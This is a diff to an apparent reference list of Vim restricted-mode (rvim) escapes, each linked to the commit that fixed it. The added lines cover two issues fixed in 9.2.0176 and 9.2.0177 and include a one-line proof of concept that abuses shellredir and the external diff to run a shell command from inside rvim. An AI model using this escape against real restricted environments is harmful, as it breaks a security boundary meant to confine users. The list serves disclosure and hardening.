@@ -97,6 +97,9 @@ fi
     * <https://huntr.com/bounties/b0a2eda1-459c-4e36-98e6-0cc7d7faccfe>
 * < 9.2.0141 [:perldo/:perl](https://github.com/vim/vim/commit/c5f283d64140112e4536ac85c15bd7caad980732)
 * < 9.2.0156 [perleval() and rubyeval()](https://github.com/vim/vim/commit/fba75cad9afd4bc5beb8acb0a7436c78c61b1214)
+* < 9.2.0176 [External diff is allowed in restricted mode](https://github.com/vim/vim/commit/8faba24ca7b2a04771865135c31b4752677da8a3) [#19696](https://github.com/vim/vim/pull/19696)
+    * `rvim -c 'set shell=/bin/bash' -c 'set diffopt-=internal' -c 'set shellredir=;/usr/bin/id>/dev/shm/proof.txt\ #>%s' -c 'e /etc/issue' -c 'diffsplit /etc/issue.net' -c 'qa!'`
+* < 9.2.0177 [Vim9: Can set environment variables in restricted mode](https://github.com/vim/vim/commit/36d0022b3ba5210103f6ebea2ab53f29966399c4) [#19705](https://github.com/vim/vim/pull/19705)
 
 <https://github.com/vim/vim/commit/3849992b16011e36a5cb5be4b127f843389b96fd>:
 
